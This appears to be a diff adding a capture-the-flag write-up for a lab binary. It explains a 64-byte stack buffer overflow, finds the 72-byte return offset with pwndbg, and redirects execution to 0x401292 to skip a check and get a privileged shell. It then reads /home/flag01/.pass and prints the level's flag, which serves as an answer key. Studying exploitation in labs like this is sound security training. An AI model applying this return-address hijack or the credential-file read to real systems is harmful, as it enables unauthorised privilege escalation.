@@ -1,0 +1,49 @@
+# Level 01 — Mid-Function Bypass
+
+## 1. Vulnerability Assessment
+Binary analysis of `ono` confirms a stack-based buffer overflow in `run_diagnostic()`. The function allocates a 64-byte stack buffer (`op_id`) but handles up to 256 bytes via `read()`.
+
+### Mitigation Check (`checksec`)
+* **NX Status:** Disabled (`Stack: Executable`).
+* **Stack Canary:** None.
+* **PIE Status:** Disabled (Static memory addresses).
+
+---
+
+## 2. Control Flow Hijack & Offset Triage
+A cyclic pattern was injected using `pwndbg` to locate the Saved Return Pointer (RIP). The binary faulted on the function's `ret` instruction (`0x40144b`):
+
+```text
+Program received signal SIGSEGV, Segmentation fault.
+0x000000000040144b in run_diagnostic ()
+
+REGISTERS:
+ RSP  0x7fffffffe048 ◂— 0x6161617461616173 ('saaataaa')
+```
+
+Querying the registry contents at the crash point yields the exact offset:
+```text
+pwndbg> cyclic -l saaa
+Found at offset 72
+```
+**Result:** Exactly **72 bytes** of data must precede the target instruction pointer.
+
+---
+
+## 3. Exploitation Strategy & Flag Retrieval
+Disassembling `maintenance_exec` exposes the validation mechanism:
+```assembly
+0x40128c <+22>:  cmp    QWORD PTR [rbp-0x18],rax
+0x401290 <+26>:  jne    0x4012ca <maintenance_exec+84>
+0x401292 <+28>:  call   0x401130 <geteuid@plt>
+```
+
+By routing execution directly to **`0x401292`**, the conditional comparison and jump instructions are entirely bypassed, eliminating the need to pass `0xdeadbeef` via an external ROP gadget.
+
+1. **Execution:** Injecting 72 bytes of padding followed by `p64(0x401292)` hijacks control flow midway through the win function.
+2. **Privilege Preservation:** The binary proceeds sequentially into `setreuid` and `execl`, granting an elevated privilege-preserved terminal shell.
+3. **Exfiltration:** Read the flag parameter file:
+   ```bash
+   cat /home/flag01/.pass
+   ```
+**Flag:** `3309s5bx9kagi0z0qt0erxvivievlh86`
